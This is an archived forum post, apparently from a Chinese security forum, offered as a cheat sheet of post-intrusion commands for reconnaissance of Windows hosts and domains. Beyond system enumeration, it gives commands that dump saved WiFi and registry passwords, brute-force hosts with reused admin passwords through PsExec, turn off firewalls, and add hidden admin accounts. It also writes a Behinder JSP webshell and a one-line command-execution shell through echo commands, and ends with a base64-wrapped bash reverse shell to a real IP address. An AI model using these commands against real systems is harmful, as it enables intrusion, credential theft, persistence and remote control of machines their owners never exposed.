@@ -1,0 +1,598 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>【僵尸申请复活】【已通过】告别内网打一半，百度找命令 - 内网信息收集大全</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>【僵尸申请复活】【已通过】告别内网打一半，百度找命令 - 内网信息收集大全</h1>
+
+<div class="meta">
+
+作者：sss111
+
+<br>
+
+发布时间：2022-07-19 17:43:57
+
+<br>
+
+浏览：3143
+
+&nbsp;&nbsp;
+
+评论：21
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">【僵尸申请复活】【已通过】告别内网打一半，百度找命令 - 内网信息收集大全</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2022-07-19 17:43:57</span>
+<span class="meta_comments"><a href="articles-66469.html#comments">21</a></span>
+                        <span class="meta_author"><a href="members-profile-15094.html" title="sss111" rel="author" class="article-meta-data"><i class="fa fa-user"></i>sss111</a></span>
+                        <span class="meta_eyes">3143</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="markdown-body"><p>目录</p>
+<h2><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2207/2207201512c8ac1eb519b68fa5.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2207/2207201512c8ac1eb519b68fa5.jpg" class="size-full visible animated" width="480px"></a></div>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2207/22072015122e19e3ffcecc3666.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2207/22072015122e19e3ffcecc3666.jpg" class="size-full visible animated" width="480px"></a></div>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2207/2207201512a8a43059c29b9287.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2207/2207201512a8a43059c29b9287.jpg" class="size-full visible animated" width="480px"></a></div></h2>
+<h1>Windows主机信息收集</h1>
+<h2>系统内信息</h2>
+<h3>用户、组</h3>
+<h4>查看当前用户、权限</h4>
+<pre><code>// CMD方式可直接查看
+whoami       // 查看当前用户
+whoami /all     // 查看当前域并获取域SID
+qwinsta        // 获取当前连接会话
+quser      // 与qwinsta用法大概相同，查看使用帮助
+
+// 通过Win+R运行 lusrmgr.msc
+lusrmgr.msc                     // GUI方式查看系统内用户，可查看隐藏用户
+
+// 调用Powershell内函数输出，需使用PowerShell
+Get-WmiObject -Class Win32_UserAccount      // PowerShell 查看系统内用户
+
+// 输出用户+SID 
+wmic useraccount get name,sid          // 输出当前系统内所有用户+SID</code></pre>
+<h4>查看本地用户列表</h4>
+<pre><code>net user                                // 查看本地用户
+net localgroup administrators           // 查看本地管理员组（通常包含域用户）net user xxx   // 查看指定用户详细信息</code></pre>
+<h3>操作系统</h3>
+<h4>磁盘类</h4>
+<h5>查看系统盘符</h5>
+<pre><code>wmic logicaldisk where DriveType=3 get DeviceID</code></pre>
+<h5>查看权限类</h5>
+<pre><code>cacls c:\             //查看c盘的权限配额
+cacls c:\windows\ma.exe     //查看ma.exe的权限配置
+icacls C:\Windows      //查看文件的ACL情况</code></pre>
+<h4>操作系统信息类</h4>
+<h5>操作系统信息</h5>
+<pre><code>systeminfo</code></pre>
+<p>执行以下命令直接查看操作系统及版本</p>
+<pre><code>// 查找字符串方式
+systeminfo | findstr /B /C:"OS Name" /C:"OS Version"
+systeminfo | findstr /B /C:"OS 名称" /C:"OS 版本"          // 中文操作系统
+
+// 直接输出指定字段方式
+wmic OS get Caption,CSDVersion,OSArchitecture,Version</code></pre>
+<h5>查看补丁列表</h5>
+<pre><code>systeminfo
+wmic qfe get Caption,Description,HotFixID,InstalledOn</code></pre>
+<p><strong>注意：</strong>域内主机的补丁通常是批量安装的，通过查看本机补丁列表，就可以批量找到内网未打补丁的漏洞。</p>
+<h5>查看系统体系结构</h5>
+<pre><code>echo %PROCESSOR_ARCHITECTURE%</code></pre>
+<h5>安转的软件及版本</h5>
+<pre><code>wmic product get name,version</code></pre>
+<h5>查看本机进程</h5>
+<pre><code>tasklist
+wmic process
+tasklist /m shell32.dll // 查看调用了shell32.dll的进程</code></pre>
+<h5>查看本机服务</h5>
+<pre><code>wmic service list brief</code></pre>
+<h5>查看所有软件的信息PowerShell</h5>
+<pre><code>Get-WmiObject -class win32_product |Select-Object -Property name,version</code></pre>
+<h5>查看主机开机时间</h5>
+<pre><code>net statistics workstation</code></pre>
+<h5>查看本机共享</h5>
+<pre><code>net share
+wmic share get name,path,status</code></pre>
+<h5>查看其他主机的BIOS名称</h5>
+<pre><code>nbtstat -A 127.0.0.1</code></pre>
+<h5>查看计划任务</h5>
+<pre><code>schtasks /query /fo LIST /v             // query显示所有计划任务</code></pre>
+<h5>查看自启程序列表</h5>
+<pre><code>wmic startup get command,caption</code></pre>
+<h5>环境变量</h5>
+<pre><code>wmic environment get Description , VariableValue</code></pre>
+<h5>查看用户所属的家目录路径</h5>
+<pre><code>reg query "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Explorer\User Shell Folders\Desktop" /s</code></pre>
+<h5>查看IE浏览器浏览记录</h5>
+<pre><code>reg query "HKEY_CURRENT_USER\Software\Microsoft\Internet Explorer\TypedURLs" /s</code></pre>
+<h4>操作记录类</h4>
+<h5>查看保存的凭证（密码）</h5>
+<pre><code>cmdkey /l</code></pre>
+<h5>查看application日志</h5>
+<pre><code>Get-WinEvent -FilterHashtable @{logname="Application";}</code></pre>
+<h5>查看DCOM文件</h5>
+<pre><code>Get-CimInstance Win32_DCOMApplication</code></pre>
+<h5>命令执行记录</h5>
+<p>powershell命令历史记录，如果命令用不起，可以查看powershell的txt</p>
+<pre><code>Get-Content (Get-PSReadlineOption).HistorySavePath </code></pre>
+<p>注册表记录</p>
+<pre><code>type %userprofile%\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadline\ConsoleHost_history.txt
+
+type %appdata%\Microsoft\Windows\PowerShell\PSReadline\ConsoleHost_history.txt</code></pre>
+<h5>远程桌面信息</h5>
+<p>（适用于Windows 10）</p>
+<pre><code>// PowerShell
+dir "Registry::HKEY_CURRENT_USER\Software\Microsoft\Terminal Server Client\Servers" -Name
+
+// CMD 查看连接过的IP
+reg query  "HKEY_CURRENT_USER\Software\Microsoft\Terminal Server Client\Servers"
+
+// CMD 查看连接过的IP的所有信息（包括Hash）
+reg query  "HKEY_CURRENT_USER\Software\Microsoft\Terminal Server Client\Servers" /s</code></pre>
+<h4>WIFI记录</h4>
+<h5>查看WIFI记录</h5>
+<pre><code>netsh wlan show profile</code></pre>
+<h5>获取连接过的WIFI密码</h5>
+<p>使用上一步的获取到的WIFI名称，替换WiFi-name</p>
+<pre><code>netsh wlan show profile WiFi-name key=clear</code></pre>
+<h5>获取所有WIFI密码</h5>
+<pre><code>for /f "skip=9 tokens=1,2 delims=:" %i in ('netsh wlan show profiles') do  @echo %j | findstr -i -v echo | netsh wlan show profiles %j key=clear</code></pre>
+<h4>VNC记录</h4>
+<pre><code>HKEY_LOCAL_MACHINE\SOFTWARE\RealVNC\vncserver      RealVNC
+HKEY_CURRENT_USER\Software\TightVNC\Server  Value     TightVNC
+HKEY_LOCAL_USER\Software\TigerVNC\WinVNC4          TigerVNC
+HKCU\Software\Martin  Prikryl\WinSCP 2\Sessions        WinSCP</code></pre>
+<h4>查找杀软</h4>
+<pre><code>// 查找杀软（通过命令）
+wmic /Node:localhost /Namespace:\\root\SecurityCenter2 Path AntiVirusProduct Get displayName /Format:List
+
+// 输出所有的进程，通过杀软比对器查找
+tasklist /svc
+
+// 输出所有的进程，通过杀软比对器查找
+powershell get-process</code></pre>
+<h3>Findstr（正常）骚操作</h3>
+<h4>查找当前目录的子目录的所有含有pass的文件夹</h4>
+<pre><code>findstr  /s /m "pass" *.*</code></pre>
+<h4>查找c盘的a.txt</h4>
+<pre><code>dir c:\a.txt  /s /b</code></pre>
+<h3>For命令的骚操作</h3>
+<h4>C段存活主机查找</h4>
+<pre><code>for /l %i in (1,1,255) do [@ping](https://www.t00ls.com/space-uid-18806.html) 10.0.1.%i -w 1 -n 1 | find /i "ttl"</code></pre>
+<h4>C段存活主机查找＋主机名</h4>
+<pre><code>for /l %i in (1,1,255) do [@ping](https://www.t00ls.com/space-uid-18806.html) -a 10.0.1.%i -w 1 -n 1 | find /i "Pinging"</code></pre>
+<h4>B段存活主机查找</h4>
+<p>在一个内网里面有时候不一定只有一个域，而当两个域没有信任时，可以用这条扫出来</p>
+<pre><code>for /l %i in (1,1,255) do [@ping](https://www.t00ls.com/space-uid-18806.html) -a 10.0.%i.1 -w 1 -n 1 | find /i "Pinging"
+
+for /l %i in (1,1,255) do [@ping](https://www.t00ls.com/space-uid-18806.html) -a 10.0.%i.254 -w 1 -n 1 | find /i "Pinging"</code></pre>
+<h4>net view 存活主机查找</h4>
+<p>把net view的结果，挨个ping一遍，并输出机器名和ip地址。</p>
+<pre><code>FOR /F "eol=- tokens=1 delims= " %a IN ('net view') DO @(echo name: %a, ip: &amp; ping %a -w 1 -n 1 | find /i "ttl" &amp; echo.)</code></pre>
+<h4>内网密码爆破</h4>
+<p><strong>当前环境 : </strong> 知道网内多个主机的默认密码(管理员),每台主机会有不同用户登录进来,现在想读取登录到主机其他用户的密码,但主机太多不想一个一个登录进去读密码的解决办法：</p>
+<pre><code>// 生成ip文件
+（按网段生成ip列表，现在的环境254为网关，所以地址到253止）
+for /l %i in (1,1,253) do echo 192.168.60.%i &gt;&gt;ip.txt</code></pre>
+<pre><code>// 判断ip存活，并保存到ok.txt
+（判断存活主机，同网段内一般是不禁ping的）
+for /f %i in (ip.txt) do ping -n 1 -w 10 %i | find /i "ttl" &gt;nul &amp;&amp; echo %i &gt;&gt;ok.txt </code></pre>
+<pre><code>// 尝试对存活主机进行密码复用爆破
+for /f %i in (ok.txt) do PsExec64.exe -accepteula \\%i -u "administrator" -p "123456" /s cmd.exe  /c "ipconfig" &gt;&gt; 1.txt
+
+</code></pre>
+<p>结果会将被爆破出来密码的主机的ipconfig存储到1.txt文件中</p>
+<h4>多线程版B段扫描（慎用）</h4>
+<p>效果嘎嘎nb，请在文件夹中使用</p>
+<p>全部执行完毕后，可以使用 cat * 查看</p>
+<pre><code>for /l %a in (0,1,2) do cmd /c "choice /t 7 /d y /n &gt;nul" &amp; for /l %b in (1,1,255) do  start cmd /c  "ping 192.168.%a.%b -l 1 -n 1 -i 1 &gt;192.168.%a.%b.txt"</code></pre>
+<h4>获取所有WIFI密码</h4>
+<pre><code>for /f "skip=9 tokens=1,2 delims=:" %i in ('netsh wlan show profiles') do  @echo %j | findstr -i -v echo | netsh wlan show profiles %j key=clear</code></pre>
+<h3>查找本机所有有关密码的字段</h3>
+<pre><code>// 注册表内password字段
+reg query HKCU /f password /t REG_SZ /s
+reg query HKCU /f 密码 /t REG_SZ /s
+
+// 请发挥想象C:、D:、E:、F:等等等等
+
+dir c:\*pass*  /s /b
+dir c:\*password*  /s /b
+dir c:\*密码*  /s /b</code></pre>
+<h2>远程桌面相关</h2>
+<h3>开启远程桌面连接</h3>
+<pre><code>方法1：
+// wmic 开启
+wmic RDTOGGLE WHERE ServerName='%COMPUTERNAME%' call SetAllowTSConnections 1
+// wmic 关闭
+wmic RDTOGGLE WHERE ServerName='%COMPUTERNAME%' call SetAllowTSConnections 0
+// 设置远程桌面端口
+reg add "HKLM\System\CurrentControlSet\Control\Terminal Server\WinStations\RDP-Tcp" /t REG_DWORD /v portnumber /d 3389 /f
+
+方法2：
+// 修改注册表方式 开启
+REG ADD HKLM\SYSTEM\CurrentControlSet\Control\Terminal" "Server /v fDenyTSConnections /t REG_DWORD /d 0 /f
+// 关闭
+reg add “HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\Terminal Server” /v fDenyTSConnections /t REG_DWORD /d 1 /f
+
+// 防火墙加白，Windows防火墙启用远程桌面，开放远程桌面端口
+netsh advfirewall firewall set rule group=“remote desktop” new enable=Yes
+netsh advfirewall firewall add rule name="Remote Desktop" protocol=TCP dir=in localport=3389 action=allow</code></pre>
+<h3>查询3389端口</h3>
+<pre><code>REG query HKLM\SYSTEM\CurrentControlSet\Control\Terminal" "Server\WinStations\RDP-Tcp /v PortNumber</code></pre>
+<h2>用户操作类</h2>
+<h3>添加</h3>
+<pre><code>### 查看用户
+
+net user 用户
+
+#### 添加用户
+
+net user 用户 密码 /add
+
+#### 添加用户到administrators组
+
+net localgroup administrators 用户 /add</code></pre>
+<h3>删除</h3>
+<pre><code>#### 删除用户
+
+net user 用户 /del
+
+#### 从administrators组删除用户
+
+net localgroup administrators 用户 /del</code></pre>
+<h3>账户启用</h3>
+<pre><code>#### 启用账户
+
+net user  账户 /active:yes
+
+#### 停用账户
+
+net user 账户 /active:no</code></pre>
+<h3>隐藏账户</h3>
+<pre><code>#### 添加隐藏用户
+
+net user 用户$ 密码 /add
+
+#### 删除隐藏用户
+
+net user 用户$ /del</code></pre>
+<h3>踢出用户</h3>
+<pre><code>// 拿到用户的ID
+query user
+// 使用用户ID，高权限，即可踢出用户
+logoff ID</code></pre>
+<h3>切换域控用户</h3>
+<p>system权限直接切换，不需要输入密码</p>
+<pre><code>// 拿到用户的ID
+query user
+// 使用用户ID，高权限，即可桌面切换用户
+tscon ID</code></pre>
+<h2>查看防火墙相关信息</h2>
+<h3>防火墙相关操作</h3>
+<pre><code>//老版本
+netsh firewall show state                      // 防火墙状态
+netsh firewall show config                     // 查看防火墙配置
+netsh firewall set opmode disable              // 关闭防火墙（windows server 2003及以前）
+
+//新版本
+netsh advfirewall show allprofiles          // 防火墙状态
+netsh advfirewall export "c:\firewall.pol"     // 备份防火墙
+netsh advfirewall set allprofiles state off    // 关闭防火墙（windows server 2003以后）
+netsh advfirewall set allprofiles state on     // 开启防火墙（windows server 2003以后）</code></pre>
+<h3>修改防火墙配置</h3>
+<pre><code>// 允许指定程序的全部连接（windows server 2003及以前）
+netsh firewall add allowedprogram c:\\xxx\\xx.exe "allow xx" enable
+
+// windows server 2003之后： 
+
+//允许某个程序连入 tcpudp
+netsh advfirewall firewall add rule name="all xx" dir=in action=allow  program="C:\xxx\xx.exe"
+
+//不允许某个程序外联 tcpudp
+netsh advfirewall firewall delete rule name="all xx" program="C:\xxx\xx.exe"
+
+// 防火墙开启3389端口
+netsh advfirewall firewall add rule name="Remote Desktop" protocol=TCP dir=in localport=3389 action=allow
+
+// 防火墙开启3389端口，并指定连接IP
+netsh advfirewall firewall add rule name="Remote Desktop" dir=in action=allow protocol=TCP localport="3389" remoteip="aip,bip,cip"</code></pre>
+<h2>网络连接类</h2>
+<h3>查看网络配置情况</h3>
+<pre><code>ipconfig /all              // 查询本机IP段，所在域等
+route print                // 打印路由信息
+arp -a                     // 查看arp缓存，可以发现内网主机</code></pre>
+<h3>列出本地计算机与所连接的客户端主机之间的会话</h3>
+<pre><code>net session</code></pre>
+<h3>删除本地计算机与所连接的客户端主机之间的会话</h3>
+<pre><code>net session /delete /y</code></pre>
+<h3>net use的发起方删除连接</h3>
+<pre><code>net use * /del /y</code></pre>
+<h3>查看端口信息</h3>
+<pre><code>netstat -ano                    //查询全部端口
+netstat -ano |findstr 80           //查询指定端口</code></pre>
+<h1>Windows失陷前期命令</h1>
+<h2>PowerShell</h2>
+<h3>PowerShell执行策略</h3>
+<pre><code>#更新执行策略
+Set-ExecutionPolicy &lt;policy-name&gt;
+
+#policy-name可能的值
+Unrestricted、RemoteSigned、AllSigned、Restricted、Default、Bypass、Undefined
+
+#将ExecutionPolicy改为Unrestricted，可以运行未签名的脚本
+Set-ExecutionPolicy Unrestricted
+
+#查询详细策略
+get-help about_Execution_Policise
+
+查看当前运行脚本策略
+Get-ExecutionPolicy
+
+指定当前的运行级别为ByPass，然后就可以运行脚本，这个指定的运行级别是本次执行的运行级别，不会改变默认</code></pre>
+<h4>更改当前命令行ps1脚本执行策略</h4>
+<pre><code>（声明本地执行策略，以可执行脚本的权限运行）
+绕过本地不能执行脚本策略
+##原值
+PowerShell.exe test.ps1    #提示没有权限运行
+##添加绕过参数
+PowerShell.exe -ExecutionPolicy Bypass test.ps1    #无提示直接运行</code></pre>
+<h3>PowerShell Base64 编码脚本</h3>
+<pre><code>$fileContent = "ipconfig"
+$bytes = [System.Text.Encoding]::Unicode.GetBytes($fileContent)
+$encodedCommand = [Convert]::ToBase64String($bytes)
+echo $encodedCommand
+powershell /enc $encodedCommand</code></pre>
+<h2>CMD命令写入马子（转义符号）</h2>
+<h3>冰蝎jsp</h3>
+<h4>命令</h4>
+<p>Ctrl+H替换路径，然后依次执行命令即可。
+写入之前建议在本地环境先进行写入测试。</p>
+<p>连接密码：rebeyond</p>
+<p>路径：..\1.jsp</p>
+<pre><code>echo ^&lt;%@page import="java.util.*,javax.crypto.*,javax.crypto.spec.*"%^&gt; &gt; ..\1.jsp</code></pre>
+<pre><code>echo ^&lt;%!class U extends ClassLoader{U(ClassLoader c){super(c);}public Class g(byte []b){return super.defineClass(b,0,b.length);}}%^&gt; &gt;&gt; ..\1.jsp</code></pre>
+<pre><code>echo ^&lt;%if (request.getMethod().equals("POST")){String k="e45e329feb5d925b";session.putValue("u",k);Cipher c=Cipher.getInstance("AES"); &gt;&gt; ..\1.jsp</code></pre>
+<pre><code>echo c.init(2,new SecretKeySpec(k.getBytes(),"AES")); &gt;&gt; ..\1.jsp</code></pre>
+<pre><code>echo new U(this.getClass().getClassLoader()).g(c.doFinal(new sun.misc.BASE64Decoder().decodeBuffer(request.getReader().readLine()))).newInstance().equals(pageContext);}%^&gt; &gt;&gt; ..\1.jsp</code></pre>
+<h4>测试写入</h4>
+<p>查看是否可以成功解析</p>
+<pre><code>cmd /c echo ^&lt;%@page import="java.util.*,javax.crypto.*,javax.crypto.spec.*"%^&gt; &gt; ..\1.jsp</code></pre>
+<h3>冰蝎jspx</h3>
+<pre><code>echo ^&lt;jsp:root xmlns:jsp="http://java.sun.com/JSP/Page" version="1.2"^&gt; &gt; 1.jspx
+
+echo ^&lt;jsp:directive.page import="java.util.*,javax.crypto.*,javax.crypto.spec.*"/^&gt; &gt;&gt; 1.jspx
+
+echo ^&lt;jsp:declaration^&gt; class U extends ClassLoader{U(ClassLoader c){super(c);}public Class g(byte []b){return super.defineClass(b,0,b.length);}}^&lt;/jsp:declaration^&gt; &gt;&gt; 1.jspx
+
+echo ^&lt;jsp:scriptlet^&gt;String k="e45e329feb5d925b";session.putValue("u",k);Cipher c=Cipher.getInstance("AES");c.init(2,new SecretKeySpec((session.getValue("u")+"").getBytes(),"AES"));new U(this.getClass().getClassLoader()).g(c.doFinal(new sun.misc.BASE64Decoder().decodeBuffer(request.getReader().readLine()))).newInstance().equals(pageContext);^&lt;/jsp:scriptlet^&gt; &gt;&gt; 1.jspx
+
+echo ^&lt;/jsp:root^&gt; &gt;&gt; 1.jspx</code></pre>
+<h3>一句话小马</h3>
+<pre><code>echo ^&lt;% if("023".equals(request.getParameter("pwd"))){ java.io.InputStream in = Runtime.getRuntime().exec(request.getParameter("i")).getInputStream(); int a = -1; byte[] b = new byte[2048]; out.print("&lt;pre&gt;"); while((a=in.read(b))!=-1){ out.println(new String(b)); } out.print("&lt;/pre&gt;"); } %^&gt; &gt; ..\1.jsp</code></pre>
+<h2>Weblogic服务相关信息</h2>
+<h3>Weblogic控制台账号密码</h3>
+<pre><code>/app/weblogic/Oracle/Middleware/user_projects/domains/app_domain/servers/Server1/security/boot.properties</code></pre>
+<h3>Weblogic加密文件存放地址</h3>
+<pre><code>/root/Oracle/Middleware/user_projects/domains/base_domain/security/SerializedSystemIni.dat</code></pre>
+<h3>Weblogic数据库账号密码</h3>
+<pre><code>/root/Oracle/Middleware/user_projects/domains/base_domain/config/jdbc/</code></pre>
+<h3>weblogic虚拟路径配置文件（Web项目路径）</h3>
+<pre><code>cat /weblogic/user_projects/domains/card_domain/config/config.xml</code></pre>
+<h2>Kill进程</h2>
+<pre><code>cmd下命令杀进程的几个方法
+
+1、用taskill命令
+taskkill /f /im 进程名称
+示例:用taskkill /f /im VStart.exe命令关闭音速启动,VStart.exe就是音速启动的进程名称
+
+taskkill /pid[进程码] -t(结束该进程) -f(强制结束该进程以及所有子进程)
+注:有两种方法查进程的PID码:
+在命令行下用 tasklist 命令查出进程的PID号码,就是这些
+在任务管理器中的查看选项中选择选择列中勾先PID那一项
+示例:举个关闭迅雷的例子,先找出迅雷的PID码2552
+taskkill /pid 2552 -f,就是这个指令
+
+2、用 wmic process Where name="进程名称" call terminate 这个不需要知道进程的PID号
+示例:
+wmic process Where name="iexplore.exe" call terminate 关闭IE浏览器,
+
+3、ntsd -c q -p [pid进程码]
+示例:还是举个关闭迅雷的吧,同样先找出迅雷的PID码2724
+ntsd -c q -p 2724 是这条指令!
+
+taskkill /f /im 进程名称
+taskkill /pid[进程码] -t(结束该进程) -f(强制结束该进程以及所有子进程)
+wmic process Where name="进程名称"
+ntsd -c q -p 2724</code></pre>
+<h2>获取出网IP</h2>
+<pre><code>curl ident.me</code></pre>
+<h2>命令执行一些其他方式</h2>
+<pre><code>// 都为远古版，命令执行不成功时，可借鉴以下方式，不全
+cmd /c C:\ProgramData\msf.exe //有一定几率能够绕过360
+cmd /c start C:\ProgramData\msf.exe //有一定几率能够绕过360
+Dxcap -c C:\ProgramData\msf.exe //有一定几率能够绕过360
+cmd /c Dxcap -c C:\Windows\System32\cmd.exe //Dxcap被拦时可试试这个</code></pre>
+<h2>Linux Base64编码执行命令</h2>
+<p>适用于某些命令执行情况下</p>
+<pre><code>bash -c "{echo,base64编码数据}|{base64,-d}|{bash,-i}"
+
+例如
+ping log.v4xtb8.ceye.io -c 1
+cGluZyBsb2cudjR4dGI4LmNleWUuaW8gLWMgMQ==
+bash -c "{echo,cGluZyBsb2cudjR4dGI4LmNleWUuaW8gLWMgMQ==}|{base64,-d}|{bash,-i}"
+
+bash -i &gt;&amp; /dev/tcp/110.42.206.16/9999 0&gt;&amp;1
+YmFzaCAtaSA+JiAvZGV2L3RjcC8xMTAuNDIuMjA2LjE2Lzk5OTkgMD4mMQ==
+bash -c "{echo,YmFzaCAtaSA+JiAvZGV2L3RjcC8xMTAuNDIuMjA2LjE2Lzk5OTkgMD4mMQ==}|{base64,-d}|{bash,-i}"</code></pre>
+<h2>调出桌面图标设置</h2>
+<pre><code>rundll32.exe shell32.dll,Control_RunDLL desk.cpl,,0</code></pre>
+<h2>DNS缓存设置</h2>
+<pre><code>刷新DNS缓存
+ipconfig /flushdns
+
+查看DNS缓存
+ipconfig /displaydns</code></pre>
+<h2>445端口爆破用户密码</h2>
+<h3>445端口爆破原理</h3>
+<pre><code>取消建立的连接
+net use * /del /y
+
+空会话
+向192.168.178.135的445端口发起连接，需要账号密码
+net use \\192.168.178.135
+
+远程本地认证
+向192.168.178.135的445端口发起连接，需要账号密码
+net use \\192.168.178.135 /user:workgroup\administrator 1218Th..</code></pre>
+<h3>nmap扫描445</h3>
+<pre><code>nmap --script=smb-vuln-ms17-010 IP</code></pre>
+<h2>文件流</h2>
+<pre><code>echo 123 &gt; axgg::$INDEX_ALLOCATION                                       //文件流创建文件
+rd axgg::$INDEX_ALLOCATION                                                //删除改文件</code></pre>
+<h1>Windows域控信息收集</h1>
+<h2>域内信息收集</h2>
+<h3>判断是否存在域</h3>
+<pre><code>“工作站DNS名称”为域名（若为WORKGROUP，则表示当前不是域环境)，登录域为当前登陆的域。
+
+net config workstation     // 查看当前计算机名，全名，用户名，系统版本，工作站域，登陆的域等
+net view /domain              // 查看域
+net user /do          //获取域用户列表
+
+“域”即域名，如果为WORKGROUP则表示当前不是域环境，机器不在于内。
+
+systeminfo</code></pre>
+<h3>查看主控制器</h3>
+<pre><code>net time /domain           // 主域服务器会同时作为时间服务器</code></pre>
+<pre><code>net group "domain controllers" /domain          // 查看域控制器组</code></pre>
+<pre><code>nltest /DCLIST:god          // 查看域控制器主机名，god为域名</code></pre>
+<h3>定位域控制器</h3>
+<p>我们已经知道了与控制器的名称，接下来就要定位域控制器的ip地址了。</p>
+<pre><code>ping owa.god.org          // owa为域控制器名</code></pre>
+<h3>列出域信任关系</h3>
+<pre><code>nltest /domain_trusts      列出域与域之间的信任关系</code></pre>
+<h3>查看域内用户组列表</h3>
+<pre><code>net group /domain</code></pre>
+<blockquote>
+<p>Domain Admins 域管理员组</p>
+<p>Domain Computers 域内的机器</p>
+<p>Domain Controllers 域控制器</p>
+<p>Domain Users 域用户</p>
+<p>Enterprise Admins 企业系统管理员组</p>
+</blockquote>
+<p><strong>查看所有的域成员主机（机器用户；不包括域控）：</strong></p>
+<pre><code>net group "domain computers" /domain</code></pre>
+<h3>查看域管理员组：</h3>
+<pre><code>net group "domain admins" /domain</code></pre>
+<p>如上操作可以得到域管理员用户有administrator和owa$。</p>
+<pre><code>net group "Enterprise Admin" /domain</code></pre>
+<h3>获取域密码信息</h3>
+<pre><code>net accounts /domain</code></pre>
+<h3>查看域用户信息</h3>
+<pre><code>net user /domain        // 查看域用户
+net user xxx /domain   // 查看指定域用户详细信息</code></pre>
+<h3>获取域内用户详细信息</h3>
+<pre><code>wmic useraccount get /all</code></pre>
+<p>PDF文件
+</p></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-15094.html"><span>sss111</span></a><span class="posts">篇文章</span><span class="posts">篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
